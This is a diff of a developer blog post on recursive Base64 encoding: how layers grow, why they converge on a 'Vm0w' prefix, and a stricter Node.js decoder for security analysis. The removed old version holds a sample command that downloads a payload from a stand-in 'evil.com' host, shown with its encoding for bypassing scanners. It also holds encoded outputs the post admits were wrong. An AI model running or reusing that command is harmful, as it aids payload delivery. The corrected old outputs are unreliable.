@@ -1,151 +1,221 @@
 +++
-title = "Triple Base64: How Attackers Hide Data in Plain Sight"
+title = "Triple Base64: How to Peel It, and Why It All Turns Into Vm0w"
 date = "2025-11-29"
 author = "Archit"
-description = "A practical guide to detecting and decoding recursive Base64 encoding, with Node.js examples and real security use cases."
+description = "What stacking Base64 does to a string, why every stack drifts toward the same prefix, and a Node.js decoder that knows when to stop. Tested against all 235,976 words in the system dictionary."
+tags = ["security", "base64", "javascript", "nodejs"]
 +++
 
-You've seen them everywhere — those strings of gibberish ending in one or two equals signs. `SGVsbG8gd29ybGQ=`. Looks random, but it's just Base64.
+This is "Hello world", Base64-encoded three times:
 
-Base64 is everywhere. It's how we send binary data over text protocols. Embed an image in CSS? Base64. That weird auth token? Probably Base64. It's usually harmless.
-
-But it's also a favorite trick for attackers who want to hide what they're doing.
-
-## What Base64 Actually Is
-
-Let's get this out of the way: **Base64 is not encryption**. Anyone can decode it. It's just a way to turn binary data into text-safe characters.
-
-It uses 64 characters: `A-Z`, `a-z`, `0-9`, `+`, and `/`. The equals signs at the end are just padding to make the length work out.
-
-Here's the basics in Node.js:
-
-```javascript
-const test = "Hello world";
-console.log("Original: ", test);
-
-// Encode to Base64
-const base64 = Buffer.from(test).toString("base64");
-console.log("Encoded: ", base64);
-// Output: SGVsbG8gd29ybGQ=
-
-// Decode back
-const decoded = Buffer.from(base64, "base64").toString("utf-8");
-console.log("Decoded: ", decoded);
-// Output: Hello world
+```text
+VTBkV2MySkhPR2RrTWpsNVlrZFJQUT09
 ```
 
-Simple enough.
+Base64 output is plain text, so nothing stops you from encoding it again, and again. People do this to hide things. A filter looking for `powershell` or `rm -rf` sees nothing in one layer of Base64. A filter that decodes once finds more Base64.
 
-## Spotting Base64 in the Wild
+This post covers what Base64 does to the bytes, what stacking it does to length, a pattern I didn't expect where every stack drifts toward the same few characters, and a decoder that peels layers off without chewing into the payload.
 
-If you're analyzing logs or API traffic, you'll want to detect Base64 automatically. The pattern is pretty predictable:
+> **A correction.** The first version of this post, from November 2025, printed the wrong double- and triple-encoded strings, and its decoder broke on almost any input that wasn't "Hello world". Every output below was run before it went in, on Node 26.
 
-- Only uses `A-Z`, `a-z`, `0-9`, `+`, `/`
-- Ends with 0, 1, or 2 equals signs
+## Three bytes in, four characters out
 
-Here's a regex that catches most of it:
+Base64 reads its input three bytes at a time. Three bytes are 24 bits. It cuts those into four 6-bit numbers, each between 0 and 63, and looks each one up in a 64-character alphabet.
+
+{{< figure src="/img/triple-base64/bits.svg" class="wide" alt="The bytes H, e and l, 0x48 0x65 0x6C, written as 24 bits, regrouped into four groups of six bits with values 18, 6, 21 and 44, which map to the characters S, G, V and s" >}}
+
+When the input runs out in the middle of a group, Base64 pads the output. One leftover byte becomes two characters plus `==`. Two leftover bytes become three characters plus `=`. "Hello world" is 11 bytes, three full groups and two left over, so it ends in a single `=`:
 
 ```javascript
-const isBase64 = (str) => {
-    const base64Regex = /^[A-Za-z0-9+/]*={0,2}$/;
-    return str.length > 0 && base64Regex.test(str);
-};
+const encode = (s) => Buffer.from(s).toString("base64");
+const decode = (b) => Buffer.from(b, "base64").toString("utf-8");
 
-const encodedString = "SGVsbG8gd29ybGQ=";
-console.log(`Is '${encodedString}' Base64?`, isBase64(encodedString)); // true
-console.log(`Is 'Not Base64!' Base64?`, isBase64("Not Base64!")); // false
+encode("Hello world"); // 'SGVsbG8gd29ybGQ='
+decode("SGVsbG8gd29ybGQ="); // 'Hello world'
 ```
 
-Fair warning: this just checks if it *looks* like Base64. It doesn't guarantee valid data. But it's a solid first filter.
+None of this is encryption. There is no key. Anyone with the string has the data.
 
-## The Recursive Trap
+## Each layer adds a third
 
-Here's where it gets interesting. Base64 output is just text. So what happens if you Base64-encode already-encoded data?
-
-You get double Base64. Do it again? Triple. Keep going and you can bury a payload under ten layers of encoding.
-
-Attackers love this. Security scanners might catch `powershell -c "Invoke-WebRequest..."`, but they're less likely to flag `VTBkV2MySkhPR1haTWpsNVlrZFJQUT09`.
-
-Watch how fast this grows:
+Four characters out for every three bytes in means each layer is about a third longer than the last, plus padding:
 
 ```javascript
-const base64 = "SGVsbG8gd29ybGQ="; // "Hello world"
-
-// Double encode
-const doubleBase64 = Buffer.from(base64).toString("base64");
-console.log("Double: ", doubleBase64);
-// Output: U0dWc2JHOGXZMjl5YkdRPQ==
-
-// Triple encode
-const tripleBase64 = Buffer.from(doubleBase64).toString("base64");
-console.log("Triple: ", tripleBase64);
-// Output: VTBkV2MySkhPR1haTWpsNVlrZFJQUT09
-
-// Let's automate this
-const recursiveEncode = (str, times) => {
-    if (times <= 0) return str;
-    const encoded = Buffer.from(str).toString("base64");
-    return recursiveEncode(encoded, times - 1);
-};
-
-// 10 layers deep
-const deeplyEncoded = recursiveEncode("Hello world", 10);
-console.log("10 layers: ", deeplyEncoded.substring(0, 50) + "...");
+let s = "Hello world";
+for (let i = 1; i <= 3; i++) {
+  s = encode(s);
+  console.log(i, s);
+}
+// 1 SGVsbG8gd29ybGQ=
+// 2 U0dWc2JHOGdkMjl5YkdRPQ==
+// 3 VTBkV2MySkhPR2RrTWpsNVlrZFJQUT09
 ```
 
-## Peeling the Onion
+{{< figure src="/img/triple-base64/growth.svg" class="wide" alt="Bar chart of the length of Hello world after 0 to 12 layers of Base64: 11, 16, 24, 32, 44, 60, 80, 108, 144, 192, 256, 344, 460. Layer 3, triple, is highlighted at 32." >}}
 
-When you're investigating something suspicious, manually decoding ten times sucks. You need code that just keeps decoding until it's done.
+Growth is the cost of hiding something this way. Ten layers turn an 11-byte message into 256 characters, and a 1 KB script into about 18 KB. If you see a suspiciously long blob of Base64 where a short value should be, that alone is worth a look.
 
-The trick is knowing when to stop. You decode, check if the result looks like more Base64, and repeat until it doesn't.
+## Every string ends up at Vm0w
+
+This turned up while testing the decoder. Encode any string enough times and it starts with `Vm0wd2Qy`. Keep going and the shared start grows.
+
+{{< figure src="/img/triple-base64/converge.svg" class="wide" alt="Table of four inputs, Hello world, rm -rf /tmp/x, a, and password, encoded eleven times. By layer 3 or 4 each starts with V, by layer 7 with Vm0, and by layer 11 with Vm0wd2Qy. The matching prefix is highlighted." >}}
+
+The reason fits in one byte. `V` is `0x56`, which is `01010110` in binary. Its top six bits are `010101`, which is 21, and character 21 of the Base64 alphabet is `V`. So any string that starts with `V` still starts with `V` after another layer.
+
+The next character works the same way. The two bits left over from `V` are `10`. If the next byte is `m`, `0x6D`, its top four bits are `0110`. Together that's `100110`, which is 38, which is `m`. So `Vm` stays `Vm`. Each layer locks in a few more characters, and the string drifts toward a fixed point that starts like this:
+
+```text
+Vm0wd2QyUXlVWGxWV0d4V1YwZDRWMVl3WkRSV01WbDNXa1JTVjAxV2JETlhhMUpU...
+```
+
+Base64 of that string starts with that string. I checked how fast real input gets there by running every word in macOS's `/usr/share/dict/words`, 235,976 of them:
+
+| Prefix | Every word has it after |
+| --- | --- |
+| `V` | 4 layers |
+| `Vm0w` | 9 layers |
+| `Vm0wd2Qy` | 11 layers |
+| `Vm0wd2QyUXlVWGxW` | 14 layers |
+
+So if a blob starts with `Vm0w`, someone has probably wrapped it many times over. It's a good string to search logs for.
+
+## The decoder that eats everything
+
+The obvious way to unwrap layers is a loop: if it looks like Base64, decode it and try again. The first version of this post did exactly that:
 
 ```javascript
+const isBase64 = (str) => str.length > 0 && /^[A-Za-z0-9+/]*={0,2}$/.test(str);
+
 const recursiveDecode = (str) => {
-    // Still looks like Base64?
-    if (isBase64(str)) {
-        const decoded = Buffer.from(str, "base64").toString("utf-8");
-        
-        // If decoding didn't change anything, we're done
-        if (decoded === str) return decoded;
-        
-        console.log(`Peeling layer... ${decoded.substring(0, 20)}...`);
-        
-        // Keep going
-        return recursiveDecode(decoded);
-    }
-    
-    // Not Base64 anymore, return what we have
-    return str;
+  if (isBase64(str)) {
+    const decoded = Buffer.from(str, "base64").toString("utf-8");
+    if (decoded === str) return decoded;
+    return recursiveDecode(decoded);
+  }
+  return str;
 };
-
-console.log("\n--- Decoding ---");
-const finalResult = recursiveDecode(deeplyEncoded);
-console.log("--- Done ---");
-console.log("Final: ", finalResult); // "Hello world"
 ```
 
-## Why Attackers Actually Do This
+It unwraps the triple-encoded "Hello world" correctly. The space in "Hello world" is the only reason. That regex accepts any run of letters and digits, of any length, so when the decoder reaches a payload with no spaces it decodes that too:
 
-Two main reasons:
+```javascript
+recursiveDecode(encode(encode(encode("password")))); // '��,�'
+recursiveDecode(encode(encode(encode("admin")))); // 'i٢'
+```
 
-### 1. Hiding Malicious Commands
+The `decoded === str` check doesn't help. Decoding always makes a string shorter, so it can never equal its input.
 
-Firewalls and WAFs look for signatures like `<script>alert(1)</script>` or `powershell -c`. Encode those commands in Base64 and suddenly they don't match the rules anymore.
+Node makes this worse by being forgiving. `Buffer.from(s, "base64")` skips characters it doesn't understand and returns whatever it managed, so a decode almost never fails:
 
-**Before:** `powershell -c "Invoke-WebRequest http://evil.com/payload.exe"`
+```javascript
+decode("SGVsbG8gd29ybGQ=!!!"); // 'Hello world'
+decode("SGVs bG8g"); // 'Hello '
+decode("@@@@"); // ''
+```
 
-**After:** `cG93ZXJzaGVsbCAtYyAiSW52b2tlLVdlYlJlcXVlc3QgaHR0cDovL2V2aWwuY29tL3BheWxvYWQuZXhlIg==`
+A decoder can't use "did the decode throw?" as its stop signal, because it never throws.
 
-Multiple layers of encoding bypass scanners that only try to decode once.
+## Three questions before every layer
 
-### 2. Stealing Data
+The fix is to ask harder questions before each layer and stop at the first no.
 
-Got access to a database and want to exfiltrate binary files? You can't just paste binary data into a URL parameter. Base64 encode it first, then send it out in chunks through normal-looking web requests.
+{{< figure src="/img/triple-base64/checks.svg" class="wide" alt="Flow diagram. The current layer goes through three checks: Base64 shape, bytes decode as text, and no control characters. Yes to all three loops back with the decoded text as the next layer. No to any check stops and returns every layer from outermost to innermost." >}}
 
-DLP systems that aren't inspecting encoded content might miss it entirely.
+```javascript
+const SHAPE = /^(?:[A-Za-z0-9+/]{4})*(?:[A-Za-z0-9+/]{2}==|[A-Za-z0-9+/]{3}=)?$/;
+const CONTROL = /[\x00-\x08\x0B\x0C\x0E-\x1F\x7F]/;
+const utf8 = new TextDecoder("utf-8", { fatal: true });
 
-## The Bottom Line
+function asText(bytes) {
+  // PowerShell's -EncodedCommand is UTF-16LE: every second byte is 0
+  const utf16 = bytes.length % 2 === 0 && bytes.every((b, i) => i % 2 === 0 || b === 0);
+  if (utf16) return bytes.toString("utf16le");
+  try {
+    return utf8.decode(bytes);
+  } catch {
+    return null; // not valid UTF-8, so not text
+  }
+}
 
-Base64 is a fundamental tool — it's how we move binary data through text systems. But that same capability makes it perfect for hiding payloads and exfiltrating data.
+export function peelOnce(s) {
+  if (s.length < 4 || !SHAPE.test(s)) return null;
+  const text = asText(Buffer.from(s, "base64"));
+  if (text === null || CONTROL.test(text)) return null;
+  return text;
+}
 
-Knowing how to programmatically detect and recursively decode Base64 layers isn't just trivia. If you're doing any security work, it's essential.
+export function peel(s, max = 64) {
+  const layers = [s];
+  while (layers.length <= max) {
+    const next = peelOnce(layers.at(-1));
+    if (next === null) break;
+    layers.push(next);
+  }
+  return layers;
+}
+```
+
+Each check closes one of the holes above:
+
+1. **Shape.** Real Base64 comes in blocks of four, with `=` only at the very end. That rules out three-quarters of the dictionary. The other 59,334 words still pass.
+2. **Text.** `TextDecoder` with `fatal: true` throws on invalid UTF-8 instead of quietly inserting `�`. Decode `test` and you get the bytes `B5 EB 2D`, which aren't valid UTF-8. This check catches 58,618 of the 59,334.
+3. **Control characters.** Some byte soup is valid UTF-8 by accident, and much of it contains NULs and escape codes that real text doesn't. This check catches 226 more.
+
+`peel` returns every layer instead of only the last one. When the answer is ambiguous, I'd rather a person see each step than trust the loop.
+
+```javascript
+peel("VTBkV2MySkhPR2RrTWpsNVlrZFJQUT09");
+// [ 'VTBkV2MySkhPR2RrTWpsNVlrZFJQUT09',
+//   'U0dWc2JHOGdkMjl5YkdRPQ==',
+//   'SGVsbG8gd29ybGQ=',
+//   'Hello world' ]
+
+peel(encode(encode(encode("password"))));
+// [ 'WTBkR2VtTXpaSFpqYlZFOQ==', 'Y0dGemMzZHZjbVE9', 'cGFzc3dvcmQ=', 'password' ]
+```
+
+## Every word in the dictionary
+
+To see how often each decoder gets it wrong, I encoded all 235,976 dictionary words three times and decoded them again.
+
+{{< figure src="/img/triple-base64/wordlist.svg" class="wide" alt="Bar chart. Out of 235,976 words encoded three times, the old decoder returned 235,974 wrong. peel returned 490 wrong, and 181 wrong when it only accepts printable ASCII." >}}
+
+The old decoder got two words right, Jean-Christophe and Jean-Pierre, because the hyphen isn't in the Base64 alphabet.
+
+`peel` gets 490 wrong, about one word in 500. Those are words that really are valid Base64 and happen to decode to valid UTF-8 without control characters. `acid` decodes to the bytes `69 C8 9D`, which is `iȝ`, a perfectly legal two-character string. No decoder can tell from the bytes alone that `acid` was the payload and `iȝ` wasn't.
+
+If you only care about English payloads, swap `CONTROL` for `/[^\t\n\r\x20-\x7E]/`, which rejects anything outside printable ASCII. That brings the misses down to 181 and loses the ability to unwrap anything with an accent or an emoji at the core. I'd keep the UTF-8 version and look at the last two layers by eye.
+
+## Where you'll see it
+
+The UTF-16LE branch in `asText` is there for PowerShell. `powershell -EncodedCommand` takes Base64, but of UTF-16LE text, so every ASCII character carries a zero byte after it. That shows up in the encoding as a repeating `A`:
+
+```javascript
+encode("Write-Output hello");
+// 'V3JpdGUtT3V0cHV0IGhlbGxv'
+Buffer.from("Write-Output hello", "utf16le").toString("base64");
+// 'VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIABoAGUAbABsAG8A'
+```
+
+Without that branch, `peel` would stop on the NUL bytes and hand you the `VwBy...` layer as the payload. With it, a UTF-16 command wrapped in two more layers of ordinary Base64 comes all the way out:
+
+```javascript
+const ps = Buffer.from("Write-Output hello", "utf16le").toString("base64");
+peel(encode(encode(ps)));
+// [ 'Vm5kQ2VVRkhhMEZrUVVKc1FVTXdRVlIzUWpGQlNGRkJZMEZD...',
+//   'VndCeUFHa0FkQUJsQUMwQVR3QjFBSFFBY0FCMUFIUUFJQUJvQUdVQWJBQnNBRzhB',
+//   'VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIABoAGUAbABsAG8A',
+//   'Write-Output hello' ]
+```
+
+That outer layer already starts with `Vm`, after only three rounds.
+
+A few things this decoder doesn't handle. JWTs and many URLs use the base64url alphabet, with `-` and `_` instead of `+` and `/` and often no padding. Node decodes it with `Buffer.from(s, "base64url")`, and `SHAPE` would need a second pattern. Payloads that were gzipped before encoding decode to binary and stop at the text check. That's the right place to stop. The next step there is `zlib`, not more Base64.
+
+## What to take from this
+
+- Base64 is three bytes to four characters. Each layer is about a third longer, so deep stacks are big.
+- Stacked Base64 drifts toward `Vm0wd2Qy...`. Seeing `Vm0w` at the start of a blob is a strong hint that it has many layers.
+- "Looks like Base64" is a weak test. About a quarter of dictionary words pass a strict shape check, and nearly all of them pass a loose regex.
+- Decode with a strict UTF-8 decoder, reject control characters, and keep every layer so a person can check the last step.
